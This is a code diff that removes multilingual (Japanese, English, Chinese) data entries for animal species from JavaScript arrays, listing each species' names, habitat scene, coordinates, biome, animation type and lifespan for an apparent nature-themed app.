-      ["fennec_fox", "フェネック", "Fennec Fox", "耳廓狐", "Vulpes zerda", "陸上哺乳類", "サハラ砂漠・月光の砂丘", "Sahara Desert Dunes", "撒哈拉沙漠月光沙丘", "25.0° N, 10.0° E", "savanna", "small_mammal", "年", 10, 14],
-      ["gray_wolf", "ハイイロオオカミ", "Gray Wolf", "灰狼", "Canis lupus", "陸上哺乳類", "イエローストーン・針葉樹の谷", "Yellowstone Conifer Valley", "黄石国家公园针叶谷", "44.6° N, 110.5° W", "arctic", "quad_grace", "年", 8, 13],
-      ["ezo_flying_squirrel", "エゾモモンガ", "Ezo Flying Squirrel", "虾夷飞鼠", "Pteromys volans orii", "陸上哺乳類", "北海道・トドマツの森", "Hokkaido Fir Forest", "北海道冷杉雪林", "43.4° N, 142.5° E", "arctic", "small_mammal", "年", 4, 6],
-      ["japanese_serow", "ニホンカモシカ", "Japanese Serow", "日本鬣羚", "Capricornis crispus", "陸上哺乳類", "日本アルプス・霧のブナ林", "Japanese Alps Beech Forest", "日本阿尔卑斯山毛榉林", "36.2° N, 137.6° E", "forest", "quad_grace", "年", 15, 20],
-      ["lion", "ライオン", "African Lion", "非洲狮", "Panthera leo", "陸上哺乳類", "タンザニア・セレンゲティ草原", "Serengeti Plains, Tanzania", "坦桑尼亚塞伦盖蒂草原", "2.3° S, 34.8° E", "savanna", "quad_heavy", "年", 12, 16],
-      ["jaguar", "ジャガー", "Jaguar", "美洲豹", "Panthera onca", "陸上哺乳類", "アマゾン川流域・水辺の密林", "Amazon Riverbank Jungle", "亚马逊河畔密林", "3.0° S, 60.0° W", "forest", "quad_grace", "年", 12, 16],
-      ["wombat", "ウォンバット", "Common Wombat", "袋熊", "Vombatus ursinus", "陸上哺乳類", "オーストラリア南東部・草原", "Southeastern Australian Meadow", "澳大利亚东南部草原", "37.5° S, 145.5° E", "forest", "quad_heavy", "年", 15, 20],
-      ["pallas_cat", "マヌルネコ", "Pallas's Cat", "兔狲", "Otocolobus manul", "陸上哺乳類", "モンゴル・乾いたステップの岩場", "Mongolian Steppe Rocks", "蒙古干燥草原岩地", "47.0° N, 105.0° E", "savanna", "small_mammal", "年", 8, 11],
-      ["alpaca", "アルパカ", "Alpaca", "羊驼", "Vicugna pacos", "陸上哺乳類", "ペルー・アンデス山脈の高地", "Andean Highlands, Peru", "秘鲁安第斯高原", "15.5° S, 70.0° W", "savanna", "quad_grace", "年", 15, 20],
-      ["red_kangaroo", "アカカンガルー", "Red Kangaroo", "红大袋鼠", "Osphranter rufus", "陸上哺乳類", "オーストラリア内陸・赤土の荒野", "Australian Red Outback", "澳大利亚内陆红土荒原", "25.0° S, 134.0° E", "savanna", "quad_grace", "年", 15, 22],
-      ["moose", "ヘラジカ", "Moose", "驼鹿", "Alces alces", "陸上哺乳類", "アラスカ・朝霧の森の湖", "Alaskan Misty Forest Lake", "阿拉斯加晨雾森林湖", "63.0° N, 150.0° W", "arctic", "quad_heavy", "年", 15, 20],
-      ["arctic_tern", "キョクアジサシ", "Arctic Tern", "北极燕鸥", "Sterna paradisaea", "鳥類", "グリーンランド・白夜の岩礁", "Greenland Midnight Sun Coast", "格陵兰极昼岩礁海岸", "72.0° N, 40.0° W", "arctic", "bird_soar", "年", 25, 32],
-      ["snowy_owl", "シロフクロウ", "Snowy Owl", "雪鸮", "Bubo scandiacus", "鳥類", "北極圏ツンドラ・白銀の地平線", "Arctic Tundra Horizon", "北极圈苔原白银地平线", "70.0° N, 140.0° W", "arctic", "bird_soar", "年", 10, 15],
-      ["indian_peafowl", "インドクジャク", "Indian Peafowl", "蓝孔雀", "Pavo cristatus", "鳥類", "インド・雨季の緑の森", "Monsoon Green Forest, India", "印度雨季绿林", "22.0° N, 78.0° E", "forest", "bird_soar", "年", 15, 20],
-      ["atlantic_puffin", "ニシツノメドリ（パフィン）", "Atlantic Puffin", "北极海鹦", "Fratercula arctica", "鳥類", "アイスランド・海風の断崖", "Icelandic Sea Cliffs", "冰岛海风断崖", "64.0° N, 21.0° W", "ocean", "bird_small", "年", 20, 28],
-      ["hummingbird", "ハチドリ", "Ruby-throated Hummingbird", "红喉北蜂鸟", "Archilochus colubris", "鳥類", "中米・雲霧林の赤い花畑", "Central American Cloud Forest", "中美洲云雾林花丛", "10.0° N, 84.0° W", "forest", "bird_small", "年", 3, 5],
-      ["blue_whale", "シロナガスクジラ", "Blue Whale", "蓝鲸", "Balaenoptera musculus", "魚類・海洋生物", "南氷洋・果てしない青い外洋", "Southern Ocean Open Waters", "南冰洋无垠蔚蓝外洋", "60.0° S, 120.0° W", "ocean", "whale", "年", 80, 95],
-      ["narwhal", "イッカク", "Narwhal", "独角鲸", "Monodon monoceros", "魚類・海洋生物", "北極海・流氷が漂う青い海", "Arctic Drift Ice Waters", "北极海浮冰水域", "74.0° N, 80.0° W", "arctic", "whale", "年", 40, 50],
-      ["sea_otter", "ラッコ", "Sea Otter", "海獭", "Enhydra lutris", "陸上哺乳類", "アラスカ湾・ケルプが揺れる入り江", "Alaskan Kelp Bay", "阿拉斯加湾海藻海湾", "58.0° N, 136.0° W", "ocean", "fish", "年", 15, 20],
-      ["bottlenose_dolphin", "ハンドウイルカ", "Bottlenose Dolphin", "宽吻海豚", "Tursiops truncatus", "魚類・海洋生物", "小笠原諸島・陽光降り注ぐ海", "Ogasawara Sunlit Sea", "小笠原群岛阳光海域", "27.0° N, 142.2° E", "ocean", "whale", "年", 30, 45],
-      ["orca", "シャチ", "Orca (Killer Whale)", "虎鲸", "Orcinus orca", "魚類・海洋生物", "知床半島沖・流氷の北の海", "Shiretoko Northern Sea", "知床半岛近海浮冰水域", "44.2° N, 145.3° E", "ocean", "whale", "年", 50, 75],
-      ["seahorse", "タツノオトシゴ", "Seahorse", "海马", "Hippocampus", "魚類・海洋生物", "瀬戸内海・アマモが揺れる浅瀬", "Seto Inland Sea Seagrass Bed", "濑户内海海草浅滩", "34.3° N, 133.2° E", "ocean", "fish", "年", 2, 4],
-      ["anglerfish", "チョウチンアンコウ", "Deep-sea Anglerfish", "灯笼鱼（琵琶鱼）", "Melanocetus johnsonii", "魚類・海洋生物", "マリアナ海溝・水深2,000mの深海", "Mariana Trench Abyss (2,000m)", "马里亚纳海沟2000米深海", "15.0° N, 145.0° E", "deepsea", "fish", "年", 15, 25],
-      ["salmon", "ベニザケ", "Sockeye Salmon", "红鲑", "Oncorhynchus nerka", "魚類・海洋生物", "アラスカ・氷河の雪解け水の川", "Alaskan Glacial River", "阿拉斯加冰川融水河", "59.0° N, 155.0° W", "river", "fish", "年", 4, 5],
-      ["giant_tortoise", "ガラパゴスゾウガメ", "Galápagos Giant Tortoise", "加拉帕戈斯象龟", "Chelonoidis niger", "爬虫類・両生類", "ガラパゴス諸島・霧の火山高原", "Galápagos Volcanic Highlands", "加拉帕戈斯火山雾原", "0.6° S, 90.3° W", "savanna", "reptile", "年", 110, 150],
-      ["axolotl", "ウーパールーパー（メキシコサラマンダー）", "Axolotl", "墨西哥钝口螈", "Ambystoma mexicanum", "爬虫類・両生類", "メキシコ・ソチミルコ湖の底", "Lake Xochimilco, Mexico", "墨西哥霍奇米尔科湖底", "19.2° N, 99.1° W", "river", "amphibian", "年", 10, 15],
-      ["japanese_giant_salamander", "オオサンショウウオ", "Japanese Giant Salamander", "日本大鲵", "Andrias japonicus", "爬虫類・両生類", "日本の山間部・苔むす渓流", "Japanese Mountain Stream", "日本山间苔藓溪流", "35.2° N, 134.8° E", "river", "amphibian", "年", 55, 75],
-      ["gecko", "ニホンヤモリ", "Schlegel's Japanese Gecko", "日本壁虎", "Gekko japonicus", "爬虫類・両生類", "古い木造の家の窓辺", "Wooden House Window, Japan", "古老木屋窗畔", "35.0° N, 135.7° E", "urban", "reptile", "年", 6, 9],
-      ["red_crowned_newt", "アカハライモリ", "Japanese Fire-bellied Newt", "红腹蝾螈", "Cynops pyrrhogaster", "爬虫類・両生類", "里山の棚田・澄んだ小川", "Satoyama Terraced Paddy Stream", "里山梯田清澈小溪", "35.4° N, 136.0° E", "river", "amphibian", "年", 15, 20],
-      ["sea_angel", "クリオネ（ハダカカメガイ）", "Sea Angel", "海天使（裸龟贝）", "Clione limacina", "魚類・海洋生物", "オホーツク海・流氷の下の海", "Sea of Okhotsk Under Drift Ice", "鄂霍次克海浮冰之下", "44.5° N, 144.0° E", "arctic", "fish", "年", 2, 3],
-      ["giant_manta", "ナンヨウマンタ", "Reef Manta Ray", "双吻前口蝠鲼", "Mobula alfredi", "魚類・海洋生物", "宮古島・光のカーテン差すサンゴ礁", "Miyako Island Coral Reef", "宫古岛光影珊瑚礁", "24.8° N, 125.3° E", "ocean", "fish", "年", 30, 45]
-    ];
-
-    const EXPANDED_WORLD_ROSTER = [
-      // 陸上哺乳類 (65種)
-      ["okapi", "オカピ", "Okapi", "霍加狓", "Okapia johnstoni", "陸上哺乳類", "コンゴ・イトゥリの熱帯雨林", "Ituri Rainforest, Congo", "刚果伊图里热带雨林", "1.4° N, 28.5° E", "forest", "quad_grace", "年", 18, 25],
-      ["japanese_macaque", "ニホンザル", "Japanese Macaque", "日本猕猴", "Macaca fuscata", "陸上哺乳類", "長野・地獄谷の温泉のほとり", "Jigokudani Hot Springs, Nagano", "长野地狱谷温泉之畔", "36.7° N, 138.4° E", "arctic", "small_mammal", "年", 20, 28],
-      ["tanuki", "ホンドタヌキ", "Japanese Raccoon Dog", "貉（狸）", "Nyctereutes procyonoides", "陸上哺乳類", "日本の里山・月明かりの竹林", "Moonlit Bamboo Grove, Japan", "日本里山月光竹林", "35.5° N, 139.2° E", "forest", "small_mammal", "年", 6, 10],
-      ["red_fox", "キタキツネ", "Ezo Red Fox", "北狐", "Vulpes vulpes schrencki", "陸上哺乳類", "北海道・白樺林と雪原の丘", "Hokkaido Birch & Snow Hills", "北海道白桦林与雪原山丘", "43.5° N, 143.0° E", "arctic", "quad_grace", "年", 6, 10],
-      ["meerkat", "ミーアキャット", "Meerkat", "狐獴", "Suricata suricatta", "陸上哺乳類", "カラハリ砂漠・赤土の草原", "Kalahari Desert Red Plains", "喀拉哈里沙漠红土草原", "26.0° S, 21.0° E", "savanna", "small_mammal", "年", 8, 12],
-      ["dromedary", "ヒトコブラクダ", "Dromedary Camel", "单峰驼", "Camelus dromedarius", "陸上哺乳類", "アラビア砂漠・黄金の砂丘", "Arabian Desert Golden Dunes", "阿拉伯沙漠金色沙丘", "23.0° N, 50.0° E", "savanna", "quad_grace", "年", 30, 40],
-      ["lynx", "オオヤマネコ", "Eurasian Lynx", "欧亚猞猁", "Lynx lynx", "陸上哺乳類", "シベリア・深い針葉樹林", "Siberian Taiga Forest", "西伯利亚幽深针叶林", "58.0° N, 95.0° E", "arctic", "quad_grace", "年", 12, 17],
-      ["wallaby", "オグロワラビー", "Swamp Wallaby", "黑尾袋鼠", "Wallabia bicolor", "陸上哺乳類", "オーストラリア東部・シダの森", "Eastern Australian Fern Woods", "澳大利亚东部蕨类森林", "33.5° S, 150.5° E", "forest", "quad_grace", "年", 10, 15],
-      ["squirrel_monkey", "コモンリスザル", "Common Squirrel Monkey", "松鼠猴", "Saimiri sciureus", "陸上哺乳類", "アマゾン川流域・樹冠の森", "Amazon Basin Treetops", "亚马逊河流域树冠层", "4.0° S, 65.0° W", "forest", "small_mammal", "年", 12, 18],
-      ["tarsier", "フィリピンメガネザル", "Philippine Tarsier", "菲律宾眼镜猴", "Carlito syrichta", "陸上哺乳類", "ボホール島・月明かりの熱帯林", "Bohol Moonlit Tropical Woods", "薄荷岛月光热带林", "9.8° N, 124.2° E", "forest", "small_mammal", "年", 12, 16],
-      ["mandrill", "マンドリル", "Mandrill", "山魈", "Mandrillus sphinx", "陸上哺乳類", "カメルーン・深い熱帯雨林", "Cameroon Deep Rainforest", "喀麦隆幽深热带雨林", "3.0° N, 11.5° E", "forest", "quad_heavy", "年", 20, 28],
-      ["orangutan", "ボルネオオランウータン", "Bornean Orangutan", "婆罗洲猩猩", "Pongo pygmaeus", "陸上哺乳類", "ボルネオ島・巨木の熱帯雨林", "Borneo Giant Tree Rainforest", "婆罗洲巨木热带雨林", "1.0° N, 114.0° E", "forest", "small_mammal", "年", 35, 45],
-      ["mountain_gorilla", "マウンテンゴリラ", "Mountain Gorilla", "山地大猩猩", "Gorilla beringei beringei", "陸上哺乳類", "ヴィルンガ山地・雲霧の森", "Virunga Cloud Forest", "维龙加山地云雾森林", "1.4° S, 29.5° E", "forest", "quad_heavy", "年", 35, 45],
-      ["black_rhino", "クロサイ", "Black Rhinoceros", "黑犀牛", "Diceros bicornis", "陸上哺乳類", "ナミビア・乾いたサバンナ", "Namibian Dry Savanna", "纳米比亚干燥草原", "19.0° S, 16.0° E", "savanna", "quad_heavy", "年", 35, 45],
-      ["plains_zebra", "サバンナシマウマ", "Plains Zebra", "平原斑马", "Equus quagga", "陸上哺乳類", "ケニア・マサイマラ大草原", "Maasai Mara Plains, Kenya", "肯尼亚马赛马拉大草原", "1.4° S, 35.1° E", "savanna", "quad_grace", "年", 20, 25],
-      ["american_bison", "アメリカバイソン", "American Bison", "美洲野牛", "Bison bison", "陸上哺乳類", "イエローストーン・冬の草原", "Yellowstone Winter Plains", "黄石国家公园冬季草原", "44.6° N, 110.5° W", "arctic", "quad_heavy", "年", 15, 22],
-      ["wolverine", "クズリ", "Wolverine", "貂熊", "Gulo gulo", "陸上哺乳類", "スカンジナビア・雪原とタイガ", "Scandinavian Snow & Taiga", "斯堪的纳维亚雪原泰加林", "66.0° N, 18.0° E", "arctic", "small_mammal", "年", 8, 13],
-      ["japanese_badger", "ニホンアナグマ", "Japanese Badger", "日本獾", "Meles anakuma", "陸上哺乳類", "日本の里山・雑木林の斜面", "Satoyama Woodland Slope, Japan", "日本里山杂木林山坡", "35.8° N, 138.9° E", "forest", "small_mammal", "年", 8, 12],
-      ["armadillo", "ココノオビアルマジロ", "Nine-banded Armadillo", "九带犰狳", "Dasypus novemcinctus", "陸上哺乳類", "テキサス・夕暮れの乾いた草原", "Texas Twilight Scrubland", "得克萨斯黄昏干燥草原", "30.0° N, 98.0° W", "savanna", "small_mammal", "年", 10, 15],
-      ["giant_anteater", "オオアリクイ", "Giant Anteater", "大食蚁兽", "Myrmecophaga tridactyla", "陸上哺乳類", "ブラジル・セラードの黄金草原", "Cerrado Golden Grasslands, Brazil", "巴西塞拉多金色草原", "15.0° S, 48.0° W", "savanna", "quad_heavy", "年", 14, 20],
-      ["pangolin", "センザンコウ", "Pangolin", "穿山甲", "Manis", "陸上哺乳類", "東南アジア・月明かりの熱帯林", "Southeast Asian Moonlit Forest", "东南亚月光热带林", "12.0° N, 102.0° E", "forest", "small_mammal", "年", 12, 18],
-      ["japanese_marten", "ホンドテン", "Japanese Marten", "日本貂", "Martes melampus", "陸上哺乳類", "日本の深い山林・新雪の尾根", "Japanese Mountain Ridge", "日本深山新雪山脊", "36.5° N, 138.0° E", "forest", "small_mammal", "年", 8, 12],
-      ["porcupine", "アフリカタテガミヤマアラシ", "Crested Porcupine", "非洲冕豪猪", "Hystrix cristata", "陸上哺乳類", "ケニア・月光の岩場とサバンナ", "Kenyan Moonlit Rocks & Savanna", "肯尼亚月光岩地与草原", "0.5° S, 37.0° E", "savanna", "small_mammal", "年", 15, 20],
-      ["asian_elephant", "アジアゾウ", "Asian Elephant", "亚洲象", "Elephas maximus", "陸上哺乳類", "スリランカ・朝霧の森と水辺", "Sri Lankan Misty Forest & Waters", "斯里兰卡晨雾森林水畔", "7.8° N, 80.7° E", "forest", "quad_heavy", "年", 55, 70],
-      ["giraffe", "アミメキリン", "Reticulated Giraffe", "网纹长颈鹿", "Giraffa reticulata", "陸上哺乳類", "ケニア・サンブルの草原", "Samburu Savanna, Kenya", "肯尼亚桑布鲁草原", "0.6° N, 37.5° E", "savanna", "quad_grace", "年", 20, 26],
-      ["hippopotamus", "カバ", "Hippopotamus", "河马", "Hippopotamus amphibius", "陸上哺乳類", "ザンビア・ルアングワ川", "Luangwa River, Zambia", "赞比亚卢安瓜河畔", "13.0° S, 31.8° E", "river", "quad_heavy", "年", 35, 45],
-      ["cheetah", "チーター", "Cheetah", "猎豹", "Acinonyx jubatus", "陸上哺乳類", "ナミビア・黄金色の大草原", "Namibian Golden Grasslands", "纳米比亚金色大草原", "20.5° S, 17.0° E", "savanna", "quad_grace", "年", 10, 14],
-      ["spotted_hyena", "ブチハイエナ", "Spotted Hyena", "斑鬣狗", "Crocuta crocuta", "陸上哺乳類", "タンザニア・星降るサバンナ", "Starlit Savanna, Tanzania", "坦桑尼亚星夜草原", "3.0° S, 35.5° E", "savanna", "quad_grace", "年", 15, 22],
-      ["african_wild_dog", "リカオン", "African Wild Dog", "非洲野犬", "Lycaon pictus", "陸上哺乳類", "ボツワナ・オカバンゴ湿原の縁", "Okavango Delta Edge, Botswana", "博茨瓦纳奥卡万戈湿地边缘", "19.5° S, 23.0° E", "savanna", "quad_grace", "年", 8, 12],
-      ["white_tailed_deer", "オジロジカ", "White-tailed Deer", "白尾鹿", "Odocoileus virginianus", "陸上哺乳類", "北米・木漏れ日の広葉樹林", "North American Sunlit Woods", "北美斑驳阳光阔叶林", "42.0° N, 75.0° W", "forest", "quad_grace", "年", 10, 14],
-      ["reindeer", "トナカイ（カリブー）", "Reindeer (Caribou)", "驯鹿", "Rangifer tarandus", "陸上哺乳類", "ラップランド・オーロラのツンドラ", "Lapland Aurora Tundra", "拉普兰极光苔原", "68.0° N, 24.0° E", "arctic", "quad_grace", "年", 12, 16],
-      ["muskox", "ジャコウウシ", "Muskox", "麝牛", "Ovibos moschatus", "陸上哺乳類", "グリーンランド・氷河のツンドラ", "Greenland Glacial Tundra", "格陵兰冰川苔原", "71.0° N, 22.0° W", "arctic", "quad_heavy", "年", 15, 20],
-      ["ibex", "アルプスアイベックス", "Alpine Ibex", "阿尔卑斯羱羊", "Capra ibex", "陸上哺乳類", "スイスアルプス・雲上の岩壁", "Swiss Alps Cloud Cliffs", "瑞士阿尔卑斯云上岩壁", "46.0° N, 7.7° E", "arctic", "quad_grace", "年", 14, 19],
-      ["chinchilla", "チンチラ", "Chinchilla", "毛丝鼠（龙猫）", "Chinchilla lanigera", "陸上哺乳類", "チリ・アンデス山脈の岩場", "Chilean Andes Rocky Slopes", "智利安第斯山脉岩地", "30.0° S, 71.0° W", "savanna", "small_mammal", "年", 10, 15],
-      ["viscacha", "ビスカーチャ", "Mountain Viscacha", "山绒鼠", "Lagidium viscacia", "陸上哺乳類", "ペルー・アンデスの岩棚", "Peruvian Andes Rock Ledges", "秘鲁安第斯山岩棚", "14.5° S, 71.5° W", "savanna", "small_mammal", "年", 10, 15],
-      ["ring_tailed_lemur", "ワオキツネザル", "Ring-tailed Lemur", "环尾狐猴", "Lemur catta", "陸上哺乳類", "マダガスカル・バオバブの森", "Madagascar Baobab Forest", "马达加斯加猴面包树林", "23.5° S, 44.5° E", "savanna", "small_mammal", "年", 16, 20],
-      ["aye_aye", "アイアイ", "Aye-aye", "指猴", "Daubentonia madagascariensis", "陸上哺乳類", "マダガスカル東部・夜の熱帯林", "Eastern Madagascar Night Forest", "马达加斯加东部夜色雨林", "17.5° S, 49.0° E", "forest", "small_mammal", "年", 18, 23],
-      ["sugar_glider", "フクロモモンガ", "Sugar Glider", "蜜袋鼯", "Petaurus breviceps", "陸上哺乳類", "ニューギニア・夜露の熱帯林", "New Guinea Dewy Rainforest", "新几内亚夜露热带林", "6.0° S, 145.0° E", "forest", "small_mammal", "年", 9, 12],
-      ["echidna", "ハリモグラ", "Short-beaked Echidna", "短吻针鼹", "Tachyglossus aculeatus", "陸上哺乳類", "オーストラリア・ユーカリの森", "Australian Eucalyptus Woods", "澳大利亚桉树落叶林", "35.0° S, 148.0° E", "forest", "small_mammal", "年", 30, 45],
-      ["quokka", "クオッカ", "Quokka", "短尾矮袋鼠", "Setonix brachyurus", "陸上哺乳類", "ロットネスト島・潮風の低木林", "Rottnest Island Coastal Woods", "罗特尼斯岛海风灌木林", "32.0° S, 115.5° E", "forest", "small_mammal", "年", 8, 11],
-      ["tasmanian_devil", "タスマニアデビル", "Tasmanian Devil", "袋獾", "Sarcophilus harrisii", "陸上哺乳類", "タスマニア島・星明かりの森", "Tasmanian Starlit Forest", "塔斯马尼亚岛星光森林", "41.8° S, 146.0° E", "forest", "small_mammal", "年", 5, 7],
-      ["clouded_leopard", "ウンピョウ", "Clouded Leopard", "云豹", "Neofelis nebulosa", "陸上哺乳類", "ネパール・ヒマラヤ山麓の霧森", "Himalayan Foothill Mist Forest", "尼泊尔喜马拉雅山麓雾林", "27.0° N, 86.0° E", "forest", "quad_grace", "年", 12, 16],
-      ["binturong", "ビントロング（クマネコ）", "Binturong", "熊狸", "Arctictis binturong", "陸上哺乳類", "マレーシア・古いイチジクの森", "Malaysian Ancient Fig Forest", "马来西亚古老榕树林", "4.0° N, 102.0° E", "forest", "small_mammal", "年", 16, 22],
-      ["sun_bear", "マレーグマ", "Sun Bear", "马来熊", "Helarctos malayanus", "陸上哺乳類", "スマトラ島・陽光差す熱帯雨林", "Sumatran Sunlit Rainforest", "苏门答腊阳光热带雨林", "0.5° S, 101.5° E", "forest", "quad_heavy", "年", 20, 28],
-      ["asiatic_black_bear", "ツキノワグマ", "Asiatic Black Bear", "亚洲黑熊", "Ursus thibetanus", "陸上哺乳類", "日本の深いブナ林・山の尾根", "Japanese Beech Forest Ridge", "日本幽深山毛榉林山脊", "36.8° N, 137.8° E", "forest", "quad_heavy", "年", 18, 25],
-      ["polar_bear", "ホッキョクグマ", "Polar Bear", "北极熊", "Ursus maritimus", "陸上哺乳類", "スヴァールバル諸島・海氷の雪原", "Svalbard Sea Ice & Snow", "斯瓦尔巴群岛海冰雪原", "78.0° N, 16.0° E", "arctic", "quad_heavy", "年", 20, 28],
-      ["brown_bear", "ヒグマ", "Ezo Brown Bear", "棕熊", "Ursus arctos", "陸上哺乳類", "知床半島・サケ遡上する原生林の川", "Shiretoko Primeval Salmon River", "知床半岛鲑鱼洄游原生林河", "44.0° N, 145.0° E", "forest", "quad_heavy", "年", 22, 30],
-      ["river_otter", "ユーラシアカワウソ", "Eurasian Otter", "欧亚水獭", "Lutra lutra", "陸上哺乳類", "スコットランド・霧と清流の入り江", "Scottish Misty Stream Cove", "苏格兰薄雾清流海湾", "57.2° N, 5.8° W", "river", "small_mammal", "年", 10, 14],
-      ["beaver", "アメリカビーバー", "American Beaver", "美洲河狸", "Castor canadensis", "陸上哺乳類", "カナダ・白樺に囲まれた森の池", "Canadian Birch Forest Pond", "加拿大白桦林静谧池塘", "50.0° N, 95.0° W", "river", "small_mammal", "年", 12, 18],
-      ["hedgehog", "ヨツユビハリネズミ", "Four-toed Hedgehog", "四趾刺猬", "Atelerix albiventris", "陸上哺乳類", "東アフリカ・夜露の草むら", "East African Dewy Grassland", "东非夜露草原", "1.0° S, 36.8° E", "savanna", "small_mammal", "年", 4, 7],
-      ["bat", "キクガシラコウモリ", "Greater Horseshoe Bat", "马铁菊头蝠", "Rhinolophus ferrumequinum", "陸上哺乳類", "日本の鍾乳洞・静寂の洞窟", "Japanese Limestone Cavern", "日本钟乳洞静谧洞窟", "34.2° N, 131.3° E", "forest", "bird_small", "年", 15, 25],
-      ["shrew", "トウキョウトガリネズミ", "Ezo Shrew", "远东鼩鼱", "Sorex minutissimus", "陸上哺乳類", "北海道・コケに覆われた針葉樹林", "Hokkaido Mossy Conifer Floor", "北海道苔藓针叶林床", "43.1° N, 144.2° E", "forest", "small_mammal", "年", 1, 2],
-      ["dormouse", "ニホンヤマネ", "Japanese Dormouse", "日本睡鼠", "Glirulus japonicus", "陸上哺乳類", "八ヶ岳山麓・苔むす森", "Yatsugatake Mossy Forest", "八岳山麓苔藓森林", "35.9° N, 138.3° E", "forest", "small_mammal", "年", 4, 6],
-      ["pika", "エゾナキウサギ", "Ezo Pika", "虾夷鼠兔", "Ochotona hyperborea yesoensis", "陸上哺乳類", "大雪山系・氷河期の岩場", "Daisetsuzan Alpine Rocks", "大雪山系冰河期岩地", "43.6° N, 142.8° E", "arctic", "small_mammal", "年", 3, 5],
-      ["harbor_seal", "ゼニガタアザラシ", "Harbor Seal", "斑海豹", "Phoca vitulina", "陸上哺乳類", "襟裳岬・波しぶきの岩礁海岸", "Cape Erimo Rocky Reefs", "襟裳岬浪花岩礁海岸", "41.9° N, 143.2° E", "ocean", "fish", "年", 25, 32],
-      ["walrus", "セイウチ", "Walrus", "海象", "Odobenus rosmarus", "陸上哺乳類", "ベーリング海・流氷の北岸", "Bering Sea Drift Ice Coast", "白令海浮冰北岸", "64.0° N, 172.0° W", "arctic", "quad_heavy", "年", 30, 40],
-      ["manatee", "アメリカマナティー", "West Indian Manatee", "西印度海牛", "Trichechus manatus", "陸上哺乳類", "フロリダ・透明な湧水の川", "Florida Crystal Spring River", "佛罗里达清澈涌泉河", "28.9° N, 82.6° W", "river", "fish", "年", 40, 60],
-      ["saiga", "サイガ", "Saiga Antelope", "高鼻羚羊", "Saiga tatarica", "陸上哺乳類", "カザフスタン・ステップの大草原", "Kazakhstan Steppe Plains", "哈萨克斯坦广阔草原", "48.0° N, 68.0° E", "savanna", "quad_grace", "年", 8, 12],
-      ["tapir", "マレーバク", "Malayan Tapir", "马来貘", "Tapirus indicus", "陸上哺乳類", "タイ南部・月明かりの熱帯雨林", "Southern Thailand Moonlit Jungle", "泰国南部月光热带雨林", "8.5° N, 98.5° E", "forest", "quad_heavy", "年", 25, 30],
-      ["caracal", "カラカル", "Caracal", "狞猫", "Caracal caracal", "陸上哺乳類", "南アフリカ・夕焼けの乾いた草原", "South African Sunset Plains", "南非晚霞干燥草原", "31.0° S, 24.0° E", "savanna", "quad_grace", "年", 12, 16],
-      ["arctic_hare", "ホッキョクウサギ", "Arctic Hare", "北极兔", "Lepus arcticus", "陸上哺乳類", "カナダ北極圏・白銀のツンドラ", "Canadian Arctic Silver Tundra", "加拿大北极圈白银苔原", "75.0° N, 95.0° W", "arctic", "small_mammal", "年", 5, 8],
-      ["red_squirrel", "キタリス", "Eurasian Red Squirrel", "欧亚红松鼠", "Sciurus vulgaris", "陸上哺乳類", "フィンランド・朝日の松の森", "Finnish Sunlit Pine Forest", "芬兰朝阳松林", "62.0° N, 26.0° E", "forest", "small_mammal", "年", 5, 8],
-      ["pronghorn", "プロングホーン", "Pronghorn", "叉角羚", "Antilocapra americana", "陸上哺乳類", "ワイオミング・風が吹き抜ける草原", "Wyoming Wind-Swept Plains", "怀俄明微风拂过的大草原", "43.0° N, 108.0° W", "savanna", "quad_grace", "年", 10, 14],
-      ["coatimundi", "ハナグマ", "South American Coati", "南美浣熊", "Nasua nasua", "陸上哺乳類", "イグアスの滝周辺・亜熱帯林", "Iguazu Subtropical Forest", "伊瓜苏瀑布周边亚热带林", "25.6° S, 54.4° W", "forest", "small_mammal", "年", 10, 14],
-      ["sea_lion", "カリフォルニアアシカ", "California Sea Lion", "加州海狮", "Zalophus californianus", "陸上哺乳類", "モントレー湾・朝霧の岩礁", "Monterey Bay Misty Reefs", "蒙特雷湾晨雾岩礁", "36.6° N, 121.9° W", "ocean", "fish", "年", 20, 28],
-
-      // 鳥類 (40種)
-      ["wandering_albatross", "ワタリアホウドリ", "Wandering Albatross", "漂泊信天翁", "Diomedea exulans", "鳥類", "南大洋・果てしない外洋の空", "Southern Ocean Open Skies", "南大洋无垠外洋上空", "50.0° S, 70.0° E", "ocean", "bird_soar", "年", 45, 60],
-      ["peregrine_falcon", "ハヤブサ", "Peregrine Falcon", "游隼", "Falco peregrinus", "鳥類", "断崖絶壁・海風と雲の大空", "Sea Cliffs & Cloud Skies", "海风与云朵交汇的断崖", "35.0° N, 139.0° E", "ocean", "bird_soar", "年", 12, 18],
-      ["japanese_crane", "タンチョウ", "Red-crowned Crane", "丹顶鹤", "Grus japonensis", "鳥類", "釧路湿原・朝霧と雪原の川辺", "Kushiro Marsh Snow River", "钏路湿原晨雾雪原河畔", "43.1° N, 144.4° E", "arctic", "bird_soar", "年", 25, 35],
-      ["flamingo", "オオフラミンゴ", "Greater Flamingo", "大红鹳", "Phoenicopterus roseus", "鳥類", "ケニア・ナクル湖の浅瀬", "Lake Nakuru Shallows, Kenya", "肯尼亚纳库鲁湖浅滩", "0.3° S, 36.1° E", "savanna", "bird_soar", "年", 30, 45],
-      ["kingfisher", "カワセミ", "Common Kingfisher", "普通翠鸟", "Alcedo atthis", "鳥類", "日本の清流・木漏れ日の渓流", "Dappled Mountain Stream, Japan", "日本斑驳阳光溪流", "35.6° N, 139.1° E", "river", "bird_small", "年", 4, 7],
-      ["japanese_bush_warbler", "ウグイス", "Japanese Bush Warbler", "日本树莺", "Horornis diphone", "鳥類", "春の里山・梅と桜の藪", "Spring Plum & Cherry Grove", "春日里山梅樱林丛", "35.0° N, 135.7° E", "forest", "bird_small", "年", 4, 6],
-      ["white_eye", "メジロ", "Warbling White-eye", "暗绿绣眼鸟", "Zosterops japonicus", "鳥類", "春の庭園・満開の椿と桜", "Spring Camellia & Cherry Garden", "春日庭院盛开山茶与樱花", "35.3° N, 139.5° E", "urban", "bird_small", "年", 4, 6],
-      ["red_flanked_bluetail", "ルリビタキ", "Red-flanked Bluetail", "红胁蓝尾鸲", "Tarsiger cyanurus", "鳥類", "奥山の針葉樹林・苔むす小道", "Mountain Conifer Moss Path", "深山针叶林苔藓小径", "36.0° N, 138.0° E", "forest", "bird_small", "年", 4, 6],
-      ["barn_swallow", "ツバメ", "Barn Swallow", "家燕", "Hirundo rustica", "鳥類", "初夏の街角・軒下の泥の巣", "Early Summer Eaves Nest", "初夏街角屋檐下泥巢", "35.7° N, 139.7° E", "urban", "bird_small", "年", 5, 8],
